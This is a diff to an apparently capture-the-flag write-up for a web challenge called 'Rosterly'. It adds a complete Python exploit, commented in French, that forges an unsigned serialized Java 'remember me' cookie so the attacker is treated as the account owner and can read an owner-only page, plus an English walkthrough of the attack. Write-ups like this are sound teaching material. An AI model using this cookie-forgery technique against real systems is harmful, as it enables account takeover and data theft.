@@ -65,6 +65,68 @@ With the forged cookie (`email = d.whitlock@northline.example`), `/portal/export
 python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com
 ```
 
+{% raw %}
+```python
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Exploit A-Z - Challenge "Rosterly" (Hack The Holiday's 2026, HARD, 250 pts)
+---------------------------------------------------------------------------
+Le cookie "remember me" `rsto_keep` est un objet Java SERIALISE et NON SIGNE
+(com.rosterly.auth.RememberToken{ issuedAt:long, email:String }). Le serveur
+desserialise ce cookie et fait confiance au champ `email` pour identifier
+l'utilisateur. Il suffit de reecrire l'email dans les octets pour usurper le
+proprietaire du compte (Dana Whitlock) et lire la "run key" reservee a l'owner.
+
+Usage : python exploit.py https://<instance>.mystery-challenges...
+"""
+import sys, re, base64, random, string, requests
+
+BASE = sys.argv[1].rstrip("/") if len(sys.argv) > 1 else "http://localhost"
+TARGET_EMAIL = "d.whitlock@northline.example"   # proprietaire (owner)
+
+def signup():
+    """Cree un compte lambda et renvoie le cookie rsto_keep (objet Java serialise)."""
+    s = requests.Session()
+    u = "u" + "".join(random.choices(string.ascii_lowercase + string.digits, k=7))
+    s.post(BASE + "/signup",
+           data={"name": "Test", "email": u + "@example.com", "password": "Passw0rd!123"},
+           allow_redirects=True, timeout=20)
+    return s.cookies.get("rsto_keep")
+
+def forge(orig_b64, new_email):
+    """Remplace la String email dans l'objet Java serialise (TC_STRING = 0x74,
+    suivi d'une longueur sur 2 octets big-endian, puis des octets UTF-8)."""
+    b = base64.b64decode(orig_b64)
+    # l'email d'origine est la derniere String de l'objet : on retrouve son prefixe
+    m = list(re.finditer(b"\x74(..)", b))           # 0x74 = TC_STRING
+    # on prend la derniere occurrence dont la longueur annoncee colle a la fin du buffer
+    for mm in reversed(m):
+        ln = int.from_bytes(mm.group(1), "big")
+        if mm.end() + ln == len(b):
+            prefix = b[:mm.start()]
+            e = new_email.encode()
+            return base64.b64encode(prefix + b"\x74" + len(e).to_bytes(2, "big") + e).decode()
+    raise RuntimeError("structure du token non reconnue")
+
+def main():
+    orig = signup()
+    print("[*] rsto_keep original :", orig[:48], "...")
+    tok = forge(orig, TARGET_EMAIL)
+    print("[*] rsto_keep forge (email =", TARGET_EMAIL, ") :", tok[:48], "...")
+
+    s = requests.Session()
+    s.cookies.set("rsto_keep", tok)
+    r = s.get(BASE + "/portal/exports", timeout=20)
+    print("[*] /portal/exports :", r.status_code, "len", len(r.text))
+    m = re.search(r"WEBVERSE\{[^}]+\}", r.text)
+    print("\n[+] FLAG :", m.group(0) if m else "(voir la section run key de /portal/exports)")
+
+if __name__ == "__main__":
+    main()
+```
+{% endraw %}
+
 ### Analysis
 
 **The attack path, end to end.** We create a plain account, which gives us a `rsto_keep` "remember me" cookie that turns out to be a serialized, cleartext, unsigned Java object containing our email. We identify the account owner (Dana Whitlock) and deduce the address from the directory email format. We then rewrite, byte by byte, the cookie's `email` String to the owner's, send the forged cookie, and the server, which deserializes and trusts the field, authenticates us as the owner. The owner-only `/portal/exports` page hands us the run key: the flag.
